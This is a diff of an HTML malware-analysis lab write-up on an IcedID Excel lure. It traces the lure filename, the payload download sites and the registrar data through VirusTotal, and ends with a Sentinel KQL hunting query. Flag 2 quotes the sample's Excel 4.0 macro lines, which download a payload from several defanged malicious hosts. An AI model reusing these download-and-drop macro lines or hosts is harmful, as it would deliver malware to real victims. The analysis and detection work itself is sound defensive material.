@@ -8,7 +8,7 @@
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=IBM+Plex+Sans:wght@400;500;600&family=IBM+Plex+Mono:wght@400;500;600&display=swap" rel="stylesheet">
 <script>try{var t=localStorage.getItem("theme");if(t==="light"||t==="dark")document.documentElement.setAttribute("data-theme",t)}catch(e){}</script>
-<link rel="stylesheet" href="../style.css?v=18895c77">
+<link rel="stylesheet" href="../style.css?v=9409377d">
 <script src="../theme.js?v=a643122c" defer></script>
 <script src="../toc.js?v=d579afb4" defer></script>
 </head>
@@ -136,7 +136,7 @@
     <div class="prose">
       <article class="flag-step" id="flag-1">
         <h3><span class="flag-chip">Flag 1</span> The lure: picking the real filename</h3>
-        <p><strong>VirusTotal → Details → Names</strong> collects every filename any submitter used. Hash-named copies are researchers' and sandboxes'; <code>sample_04.xlsx</code> and <code>717.xlsx</code> are collection names. <strong>document-1982481273.xlsm</strong> is the only name that looks victim-facing <em>and</em> carries the macro-enabled extension. First submission was 2021-03-31; the 2006 creation time is an Office template default, not a build date.</p>
+        <span class="use-anchor" id="use-virustotal-details-names-history"></span><p><strong>VirusTotal → Details → Names</strong> collects every filename any submitter used. Hash-named copies are researchers' and sandboxes'; <code>sample_04.xlsx</code> and <code>717.xlsx</code> are collection names. <strong>document-1982481273.xlsm</strong> is the only name that looks victim-facing <em>and</em> carries the macro-enabled extension. First submission was 2021-03-31; the 2006 creation time is an Office template default, not a build date.</p>
         <div class="evidence">
           <img src="images/icedid/01-vt-names.jpg" alt="VirusTotal names list including document-1982481273.xlsm" loading="lazy">
           <p class="diagram-caption">The names other submitters used.</p>
@@ -146,7 +146,7 @@
 
       <article class="flag-step" id="flag-2">
         <h3><span class="flag-chip">Flag 2</span> The payload and its 5 download sites</h3>
-        <p><strong>Behavior → Memory Pattern URLs</strong> exposed the payload path <code>/ds/3003.gif</code>. A public sandbox's extracted config shows the macro itself:</p>
+        <span class="use-anchor" id="use-virustotal-behavior-memory-pattern-urls"></span><p><strong>Behavior → Memory Pattern URLs</strong> exposed the payload path <code>/ds/3003.gif</code>. A public sandbox's extracted config shows the macro itself:</p>
         <pre class="code-block" tabindex="0"><code>=CALL("URLMon","URLDownloadToFileA","JCCB",0,"https://metaflip[.]io/ds/3003.gif","..\ksjvoefv.skd")
 =CALL("URLMon","URLDownloadToFileA","JCCB",0,"https://partsapp[.]com[.]br/ds/3003.gif","..\ksjvoefv.skd1")
 =CALL("URLMon","URLDownloadToFileA","JCCB",0,"https://columbia.aula-web[.]net/ds/3003.gif","..\ksjvoefv.skd2")
@@ -166,7 +166,7 @@
 
       <article class="flag-step" id="flag-3">
         <h3><span class="flag-chip">Flag 3</span> Infrastructure, and why WHOIS goes stale</h3>
-        <p><strong>Relations → Contacted Domains</strong> puts detections, creation date and registrar in one table. After filtering out benign infrastructure – Amazon, Let's Encrypt, Microsoft CDNs – the lab's expected answer is NameCheap. Today's data only partly supports it: <code>agenbolatermurah.com</code> shows NameCheap but was <strong>created on 2026-05-04</strong>, years after the 2021 campaign, so it expired and was re-registered. <code>metaflip.io</code> now shows Backorder Ltd, a drop-catching registrar.</p>
+        <span class="use-anchor" id="use-virustotal-relations-contacted-domains"></span><p><strong>Relations → Contacted Domains</strong> puts detections, creation date and registrar in one table. After filtering out benign infrastructure – Amazon, Let's Encrypt, Microsoft CDNs – the lab's expected answer is NameCheap. Today's data only partly supports it: <code>agenbolatermurah.com</code> shows NameCheap but was <strong>created on 2026-05-04</strong>, years after the 2021 campaign, so it expired and was re-registered. <code>metaflip.io</code> now shows Backorder Ltd, a drop-catching registrar.</p>
         <p>WHOIS is a point-in-time fact. Compare a domain's creation date with the campaign date before attributing infrastructure, and use passive DNS or historical WHOIS for old cases.</p>
         <div class="evidence">
           <img src="images/icedid/04-contacted-domains.jpg" alt="VirusTotal contacted domains with created dates and registrars" loading="lazy">
@@ -205,7 +205,7 @@
 
       <h3>Detect it in Microsoft Sentinel</h3>
       <p>Hunting starting points written against the Defender XDR schema, not tuned rules, and not run against this lab:</p>
-      <p><strong>Excel reaching the download domains</strong></p>
+      <span class="use-anchor" id="use-kql-excel-ioc-domains"></span><p><strong>Excel reaching the download domains</strong></p>
       <pre class="code-block" tabindex="0"><code>let iocDomains = dynamic(["metaflip.io","partsapp.com.br","aula-web.net",
                           "tajushariya.com","agenbolatermurah.com"]);
 DeviceNetworkEvents
